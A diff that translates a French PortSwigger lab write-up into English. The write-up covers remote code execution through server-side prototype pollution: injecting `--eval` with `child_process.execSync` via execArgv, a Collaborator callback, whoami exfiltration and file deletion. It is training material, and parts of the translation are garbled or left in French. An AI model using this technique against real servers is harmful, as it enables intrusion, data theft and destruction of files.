@@ -1,24 +1,43 @@
 ---
+description: >-
+  Remote Code Execution via Server-side Prototype Pollution notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code-branch
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Remote Code Execution via Server-side Prototype Pollution
 
-# Exécution de code à distance via pollution de prototype côté serveur
-
-### Remote code execution via server-side prototype pollution
+### Remote Code Execution via Server-side Prototype Pollution
 
 {% embed url="https://portswigger.net/web-security/prototype-pollution/server-side/lab-remote-code-execution-via-server-side-prototype-pollution" %}
 
-#### Contexte du lab
+#### Lab Context
 
-* Application basée sur **Node.js** et le framework **Express**.
-* Vulnérabilité : **server-side prototype pollution** car l’application fusionne de manière non sécurisée une entrée contrôlée par l’utilisateur dans un objet JavaScript côté serveur.
-* Objectif : polluer `Object.prototype` afin d’injecter des commandes système qui seront ensuite exécutées par le serveur, puis **supprimer** `/home/carlos/morale.txt`.
-* Connexion fournie : `wiener:peter` (dans ce lab, on a déjà des privilèges élevés et l’accès aux fonctionnalités admin).
+* Application based on **Node.js** and the framework **Express**.
+* Vulnerability: **server-side prototype pollution** because the application unsecuredly merges a user-controlled input into a JavaScript server-side object.
+* Objective: To pollute `Object.prototype` in order to inject system commands which will then be executed by the server, then **delete** `/home/carlos/morale.txt`.
+* Connection provided: `wiener:peter` (in this lab we already have high privileges and access to admin features).
 
-#### Point d’entrée vulnérable : mise à jour d’adresse
+#### Vulnerable Point of Entry: Address Update
 
-On observe que la fonctionnalité _update address_ accepte un JSON.\
-On peut y inclure une pollution via `constructor.prototype` (preuve que la fusion est dangereuse) :
+The  update address  function accepts a JSON. \
+It can include pollution via `constructor.prototype` (proof that fusion is dangerous):
 
 ```json
 {
@@ -41,16 +60,16 @@ On peut y inclure une pollution via `constructor.prototype` (preuve que la fusio
 
 <figure><img src="../../.gitbook/assets/{1BE9946C-010D-4784-89B3-830CB89FFC7D}.png" alt=""><figcaption></figcaption></figure>
 
-#### Fonctionnalité “gadget” : Maintenance jobs (admin)
+#### Functionality
 
 En tant qu’admin, on voit un bouton **Run maintenance jobs**.
 
-Quand on clique, l’application exécute des tâches (ex : cleanup) et affiche :
+When you click, the application performs tasks (e.g. cleanup) and displays:
 
-* _Database cleanup_ → succès
-* _Filesystem cleanup_ → succès
+*  Database cleanup  → success
+*  Filesystem cleanup  → success
 
-Le client envoie un JSON similaire :
+The client sends a similar JSON:
 
 ```json
 {
@@ -63,7 +82,7 @@ Le client envoie un JSON similaire :
 }
 ```
 
-Et le serveur répond avec :
+And the server answers with:
 
 ```json
 {
@@ -82,20 +101,20 @@ Et le serveur répond avec :
 }
 ```
 
-Observation clé : en arrière-plan, il semble qu’un process Node.js lance ces tâches via un mécanisme du type **child\_process**.
+Key observation: in the background, it seems that a Node.js process launches these tasks via a **child\ process** mechanism.
 
 {% embed url="https://nodejs.org/api/child_process.html" %}
 
-#### Exploitation : injecter des arguments Node via `execArgv`
+#### Exploitation : Injecter Des Arguments Node via `execArgv`
 
-Dans Node.js, certaines exécutions peuvent passer des arguments au runtime via `execArgv`.\
-Idée : polluer `Object.prototype.execArgv` pour injecter un `--eval=...` qui exécute une commande système via `child_process.execSync`.
+In Node.js, some executions can pass arguments to runtime via `execArgv`. \
+Idea: pollute `Object.prototype.execArgv` to inject a `--eval=...` that executes a system command via `child_process.execSync`.
 
 ```javascript
 --eval=require('child_process').execSync('id')
 ```
 
-Payload utilisé (test de callback vers Burp Collaborator via `curl`) :
+Payload used (callback test to Burp Collaborator via `curl`):
 
 ```json
 "__proto__": {
@@ -105,17 +124,17 @@ Payload utilisé (test de callback vers Burp Collaborator via `curl`) :
 }
 ```
 
-Ensuite, on déclenche **Run maintenance jobs** pour forcer l’application à lancer le process qui réutilise `execArgv`.
+Then we trigger **Run maintenance jobs** to force the application to start the process that reuses `execArgv`.
 
 <figure><img src="../../.gitbook/assets/{6C7A09B8-0D1A-4939-863D-64C5072F78DA}.png" alt=""><figcaption></figcaption></figure>
 
-On reçoit bien une requête sur le Collaborator → exécution confirmée.
+We do receive a request on the Collaborator → execution confirmed.
 
 <figure><img src="../../.gitbook/assets/{357004E2-A11A-47DE-9808-4088989EB857}.png" alt=""><figcaption></figcaption></figure>
 
-#### Vérification du contexte : exfiltrer `whoami`
+#### Context Verification: Exfilter `whoami`
 
-On peut exfiltrer le user via un sous-domaine dynamique :
+You can exfil the user via a dynamic subdomain:
 
 {% code overflow="wrap" %}
 ```json
@@ -123,13 +142,13 @@ On peut exfiltrer le user via un sous-domaine dynamique :
 ```
 {% endcode %}
 
-Réception : `carlos`
+Reception: `carlos`
 
 <figure><img src="../../.gitbook/assets/{633F34DC-A198-4695-BFBE-B6A04D61C317}.png" alt=""><figcaption></figcaption></figure>
 
-#### Étape finale : suppression du fichier demandé
+#### Final Step: Delete the Requested File
 
-On envoie une pollution propre avec la commande de suppression :
+Clean pollution is sent with the removal command:
 
 ```json
 {
@@ -147,6 +166,6 @@ On envoie une pollution propre avec la commande de suppression :
 }
 ```
 
-Puis on relance **Maintenance jobs** pour déclencher l’exécution.
+Then we restart **Maintenance jobs** to trigger execution.
 
-Résultat attendu : le fichier `/home/carlos/morale.txt` est supprimé et le lab est validé.
+Expected result: `/home/carlos/morale.txt` file deleted and lab validated.
